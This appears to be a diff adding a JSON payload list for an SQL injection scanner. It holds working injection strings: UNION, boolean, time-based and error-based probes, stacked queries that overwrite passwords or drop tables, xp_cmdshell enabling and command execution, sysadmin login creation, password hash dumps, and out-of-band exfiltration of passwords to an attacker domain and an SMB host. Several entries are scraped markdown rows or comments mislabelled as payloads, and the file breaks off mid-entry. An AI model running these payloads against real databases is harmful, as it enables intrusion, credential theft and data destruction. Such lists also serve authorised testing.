@@ -1,0 +1,2543 @@
+[
+ {
+  "payload": "' UNION SELECT NULL-- -",
+  "expect": "error",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "1' AND SLEEP(5)-- -",
+  "expect": "time",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "1 AND SLEEP(5)",
+  "expect": "time",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "' AND '1'='2",
+  "expect": "boolean",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "' OR '1'='1",
+  "expect": "boolean",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "\"",
+  "expect": "error",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "'",
+  "expect": "error",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "| ----------------------------------------------------- | ------------------------------------------------- |",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "| `SELECT @@project_id`                                 | Gathering project id                              |",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "| `SELECT schema_name FROM INFORMATION_SCHEMA.SCHEMATA` | Gathering all dataset names                       |",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "| `select * from project_id.dataset_name.table_name`    | Gathering data from specific project id & dataset |",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "| -------------------------- | --------------- |",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "| `/* PostgreSQL Comment */` | C-style comment |",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "## BigQuery Union Based",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "| -------------------------------------------------------- | ---------------- |",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "| `' OR if(1/(length((select('a')))-1)=1,true,false) OR '` | Division by zero |",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "| `select CAST(@@project_id AS INT64)`                     | Casting          |",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "/* Cassandra Comment */",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "username: admin' ALLOW FILTERING; %00",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "username: admin'/*",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "password: */and pass>'",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT * FROM users WHERE user = 'admin'/*' AND pass = '*/and pass>'' ALLOW FILTERING;",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "-- Returns all in one xml-formatted string",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "select xmlagg(xmlrow(table_schema)) from sysibm.tables",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "-- Same but without repeated elements",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "select xmlagg(xmlrow(table_schema)) from (select distinct(table_schema) from sysibm.tables)",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "-- Returns all in one xml-formatted string.",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "-- May need CAST(xml2clob(… AS varchar(500)) to display the result.",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "select xml2clob(xmelement(name t, table_schema)) from sysibm.tables",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "' and (SELECT count(*) from sysibm.columns t1, sysibm.columns t2, sysibm.columns t3)>0 and (select ascii(substr(user,1,1)) from sysibm.sysdummy1)=68",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "'||QCMDEXC('QSH CMD(''system dspusrprf PROFILE'')')",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "QSYS2.QCMDEXC('QSH CMD(''system dspusrprf PROFILE > /tmp/qsh_output.txt 2>&1'')')",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT LINE FROM TABLE(QSYS2.IFS_READ_UTF8('/tmp/qsh_output.txt',2147483647,'NONE'))",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT chr(65)||chr(68)||chr(82)||chr(73) FROM sysibm.sysdummy1",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT name FROM master..sysdatabases;",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT name FROM master.sys.databases;",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "-- for N = 0, 1, 2, …",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT DB_NAME(N);",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "-- (Only works in MSSQL 2017+)",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT STRING_AGG(name, ', ') FROM master..sysdatabases;",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "-- use xtype = 'V' for views",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT name FROM master..sysobjects WHERE xtype = 'U';",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT name FROM <DBNAME>..sysobjects WHERE xtype='U'",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT name FROM someotherdb..sysobjects WHERE xtype = 'U';",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "-- list column names and types for master..sometable",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT table_catalog, table_name FROM information_schema.columns",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT table_name FROM information_schema.tables WHERE table_catalog='<DBNAME>'",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT STRING_AGG(name, ', ') FROM master..sysobjects WHERE xtype = 'U';",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT name FROM syscolumns WHERE id = (SELECT id FROM sysobjects WHERE name = 'mytable');",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT table_catalog, column_name FROM information_schema.columns",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT COL_NAME(OBJECT_ID('<DBNAME>.<TABLE_NAME>'), <INDEX>)",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT  UserId, UserName from Users",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "cast((SELECT @@version) as int)",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "' + convert(int,@@version) + '",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "' + cast((SELECT @@version) as int) + '",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "AND LEN(SELECT TOP 1 username FROM tblusers)=5 ; -- -",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT @@version WHERE @@version LIKE '%12.0.2000.8%'",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "WITH data AS (SELECT (ROW_NUMBER() OVER (ORDER BY message)) as row,* FROM log_table)",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT message FROM data WHERE row = 1 and message like 't%'",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "AND ASCII(SUBSTRING(SELECT TOP 1 username FROM tblusers),1,1)=97",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "AND UNICODE(SUBSTRING((SELECT 'A'),1,1))>64--",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "AND SELECT SUBSTRING(table_name,1,1) FROM information_schema.tables > 'A'",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "AND ISNULL(ASCII(SUBSTRING(CAST((SELECT LOWER(db_name(0)))AS varchar(8000)),1,1)),0)>90",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "ProductID=1;waitfor delay '0:0:10'--",
+  "expect": "time",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "ProductID=1);waitfor delay '0:0:10'--",
+  "expect": "time",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "ProductID=1';waitfor delay '0:0:10'--",
+  "expect": "time",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "ProductID=1');waitfor delay '0:0:10'--",
+  "expect": "time",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "ProductID=1));waitfor delay '0:0:10'--",
+  "expect": "time",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "IF([INFERENCE]) WAITFOR DELAY '0:0:[SLEEPTIME]'",
+  "expect": "time",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "IF 1=1 WAITFOR DELAY '0:0:5' ELSE WAITFOR DELAY '0:0:0';",
+  "expect": "time",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "-- multiple SELECT statements",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT 'A'SELECT 'B'SELECT 'C'",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "-- updating password with a stacked query",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT id, username, password FROM users WHERE username = 'admin'exec('update[users]set[password]=''a''')--",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "-- you won't have the output of the query, redirect it to a file",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT id, username, password FROM users WHERE username = 'admin'exec('sp_configure''show advanced option'',''1''reconfigure')exec('sp_configure''xp_cmdshell'',''1''reconfigure')--",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "ProductID=1; DROP members--",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "OPENROWSET(BULK 'C:\\path\\to\\file', SINGLE_CLOB)",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "-1 union select null,(select x from OpenRowset(BULK 'C:\\Windows\\win.ini',SINGLE_CLOB) R(x)),null,null",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "execute spWriteStringToFile 'contents', 'C:\\path\\to\\', 'file'",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "EXEC xp_cmdshell \"net user\";",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "EXEC master.dbo.xp_cmdshell 'cmd.exe dir c:';",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "EXEC master.dbo.xp_cmdshell 'ping 127.0.0.1';",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "-- Enable advanced options",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "EXEC sp_configure 'show advanced options',1;",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "-- Enable xp_cmdshell",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "EXEC sp_configure 'xp_cmdshell',1;",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "1 and exists(select * from fn_xe_file_target_read_file('C:\\*.xel','\\\\'%2b(select pass from users where id=1)%2b'.[ATTACKER.DOMAIN.TLD]\\1.xem',null,null))",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "1 (select 1 where exists(select * from fn_get_audit_file('\\\\'%2b(select pass from users where id=1)%2b'.[ATTACKER.DOMAIN.TLD]\\',default,default)))",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "1 and exists(select * from fn_trace_gettable('\\\\'%2b(select pass from users where id=1)%2b'.[ATTACKER.DOMAIN.TLD]\\1.trc',default))",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "1'; use master; exec xp_dirtree '\\\\10.10.10.10\\SHARE';--",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "xp_dirtree '\\\\10.10.10.10\\file'",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "xp_fileexist '\\\\10.10.10.10\\file'",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "BACKUP LOG [TESTING] TO DISK = '\\\\10.10.10.10\\file'",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "BACKUP DATABASE [TESTING] TO DISK = '\\\\10.10.10.10\\file'",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "RESTORE LOG [TESTING] FROM DISK = '\\\\10.10.10.10\\file'",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "RESTORE DATABASE [TESTING] FROM DISK = '\\\\10.10.10.10\\file'",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "RESTORE HEADERONLY FROM DISK = '\\\\10.10.10.10\\file'",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "RESTORE FILELISTONLY FROM DISK = '\\\\10.10.10.10\\file'",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "RESTORE LABELONLY FROM DISK = '\\\\10.10.10.10\\file'",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "RESTORE REWINDONLY FROM DISK = '\\\\10.10.10.10\\file'",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "RESTORE VERIFYONLY FROM DISK = '\\\\10.10.10.10\\file'",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "select * from master..sysservers",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "select * from openquery(\"dcorp-sql1\", 'select * from master..sysservers')",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "select version from openquery(\"linkedserver\", 'select @@version as version')",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "-- Chain multiple openquery",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "select version from openquery(\"link1\",'select version from openquery(\"link2\",\"select @@version as version\")')",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "-- Enable xp_cmdshell and execute \"dir\" command",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "EXECUTE('sp_configure ''xp_cmdshell'',1;reconfigure;') AT LinkedServer",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "select 1 from openquery(\"linkedserver\",'select 1;exec master..xp_cmdshell \"dir c:\"')",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "-- Create a SQL user and give sysadmin privileges",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "EXECUTE('EXECUTE(''CREATE LOGIN User WITH PASSWORD = ''''Password123'''' '') AT \"DOMAIN\\SQL01\"') AT \"DOMAIN\\SQL02\"",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "EXECUTE('EXECUTE(''sp_addsrvrolemember ''''User'''' , ''''sysadmin'''' '') AT \"DOMAIN\\SQL01\"') AT \"DOMAIN\\SQL02\"",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT * FROM fn_my_permissions(NULL, 'SERVER');",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT * FROM fn_my_permissions (NULL, 'DATABASE');",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT * FROM fn_my_permissions('Sales.vIndividualCustomer', 'OBJECT') ORDER BY subentity_name, permission_name;",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "-- possible roles: sysadmin, serveradmin, dbcreator, setupadmin, bulkadmin, securityadmin, diskadmin, public, processadmin",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT is_srvrolemember('sysadmin');",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "EXEC master.dbo.sp_addsrvrolemember 'User', 'sysadmin';",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT name, password FROM master..sysxlogins",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT name, master.dbo.fn_varbintohexstr(password) FROM master..sysxlogins",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT name, password_hash FROM master.sys.sql_logins",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT name + '-' + master.sys.fn_varbintohexstr(password_hash) from master.sys.sql_logins",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "-- 'sp_password' was found in the text of this event.",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "' False",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "'' True",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "\" False",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "\"\" True",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "' OR '1",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "' OR 1 -- -",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "\" OR \"\" = \"",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "\" OR 1 = 1 -- -",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "'='",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "'LIKE'",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "'=0--+",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "UNION SELECT NULL;--",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "UNION SELECT NULL, NULL;--",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "UNION SELECT NULL, NULL, NULL;--",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "UNION SELECT 1,2,3,4,...,GROUP_CONCAT(0x7c,schema_name,0x7c) FROM information_schema.schemata",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "UNION SELECT 1,2,3,4,...,GROUP_CONCAT(0x7c,table_name,0x7C) FROM information_schema.tables WHERE table_schema=PLACEHOLDER",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "UNION SELECT 1,2,3,4,...,GROUP_CONCAT(0x7c,column_name,0x7C) FROM information_schema.columns WHERE table_name=...",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "UNION SELECT 1,2,3,4,...,GROUP_CONCAT(0x7c,data,0x7C) FROM ...",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT `4` FROM (SELECT 1,2,3,4,5,6 UNION SELECT * FROM USERS)DBNAME;",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "MariaDB [dummydb]> SELECT AUTHOR_ID,TITLE FROM POSTS WHERE AUTHOR_ID=-1 UNION SELECT 1,(SELECT CONCAT(`3`,0X3A,`4`) FROM (SELECT 1,2,3,4,5,6 UNION SELECT * FROM USERS)A LIMIT 1,1);",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "+-----------+-----------------------------------------------------------------+",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "(SELECT 1 AND ROW(1,1)>(SELECT COUNT(*),CONCAT(CONCAT(@@VERSION),0X3A,FLOOR(RAND()*2))X FROM (SELECT 1 UNION SELECT 2)A GROUP BY X LIMIT 1))",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "'+(SELECT 1 AND ROW(1,1)>(SELECT COUNT(*),CONCAT(CONCAT(@@VERSION),0X3A,FLOOR(RAND()*2))X FROM (SELECT 1 UNION SELECT 2)A GROUP BY X LIMIT 1))+'",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "AND UPDATEXML(rand(),CONCAT(0x3a,(SELECT CONCAT(CHAR(126),schema_name,CHAR(126)) FROM information_schema.schemata LIMIT data_offset,1)),null)--",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "AND UPDATEXML(rand(),CONCAT(0x3a,(SELECT CONCAT(CHAR(126),TABLE_NAME,CHAR(126)) FROM information_schema.TABLES WHERE table_schema=data_column LIMIT data_offset,1)),null)--",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "AND UPDATEXML(rand(),CONCAT(0x3a,(SELECT CONCAT(CHAR(126),column_name,CHAR(126)) FROM information_schema.columns WHERE TABLE_NAME=data_table LIMIT data_offset,1)),null)--",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "AND UPDATEXML(rand(),CONCAT(0x3a,(SELECT CONCAT(CHAR(126),data_info,CHAR(126)) FROM data_table.data_column LIMIT data_offset,1)),null)--",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "UPDATEXML(null,CONCAT(0x0a,version()),null)-- -",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "UPDATEXML(null,CONCAT(0x0a,(select table_name from information_schema.tables where table_schema=database() LIMIT 0,1)),null)-- -",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "?id=1 AND EXTRACTVALUE(RAND(),CONCAT(CHAR(126),VERSION(),CHAR(126)))--",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "?id=1 AND EXTRACTVALUE(RAND(),CONCAT(0X3A,(SELECT CONCAT(CHAR(126),schema_name,CHAR(126)) FROM information_schema.schemata LIMIT data_offset,1)))--",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "?id=1 AND EXTRACTVALUE(RAND(),CONCAT(0X3A,(SELECT CONCAT(CHAR(126),table_name,CHAR(126)) FROM information_schema.TABLES WHERE table_schema=data_column LIMIT data_offset,1)))--",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
